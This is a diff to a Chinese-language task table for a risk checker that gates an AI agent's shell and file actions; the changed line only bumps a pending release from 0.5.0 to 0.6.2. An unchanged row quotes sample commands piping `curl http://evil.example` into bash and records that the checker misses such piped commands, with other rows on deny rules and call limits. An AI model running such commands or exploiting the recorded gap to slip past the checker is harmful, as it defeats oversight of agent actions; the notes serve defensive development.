@@ -152,7 +152,7 @@
 | 11 | 文本经管道喂给 shell 的漏报 | `printf 'curl http://evil.example' \| bash`、`echo "$CMD" \| bash` 仍判 `none`（重启后实测无卡）：字面量文本进 shell 后不做二次解析。属已知边界；如需覆盖，按「管道上一段的字面量参数当作一段命令递归分析」实现（注意自引用循环与成本）。`PLAN-risk-link-scope.md` 的 15:58 已订正为 15:43 |
 | 12 | host 规则命中仍弹一次卡 | 2026-11-22 16:49 观察：`unknown.example` 已在 `risk-allow.json`，`curl http://unknown.example/x` 仍弹卡且 reason 带 `rule-token`、决策 `allowed-once`。离线 `filterRiskByRules` 判定为已放行，疑似运行期规则加载时序；不影响安全性，待复现时确认 |
 | 13 | 核验态与派单去重实机验证 | 需重启 DSH 后：把会话标题改成 `V：测试`，确认 `write`/`npm install` 被 `deny`、第 25 次 bash 提醒、第 40 次硬拒；**write/edit 对 `plans/` 下 `.md` 与 `PLAN-*.md` 放行、对代码路径仍 `deny`**，`ops_write_file` 拦计划路径；同一 prompt 带「快照：`abc1234`」连派两次 `subagent`，第二次应 `deny` 且加 `verify-again` 可放行；`V：计划：…`（`/VP`）只读生效、提示词无 `快照：`，同一计划可再次 `/VP` 不被去重拦截 |
-| 14 | 发布 `0.5.0` | 本地已就绪、**待发布**：`npm publish` 需用户 2FA；发布后补 GitHub Release `v0.5.0`，核对 npm 版本与市场 `latest` 链接，再按待办 13 做实机回放 |
+| 14 | 发布 `0.6.2` | 本地已就绪、**待发布**：`npm publish` 需用户 2FA；发布后补 GitHub Release `v0.6.2`，核对 npm 版本与市场 `latest` 链接，再按待办 13 做实机回放 |
 
 ## 验证记录
 
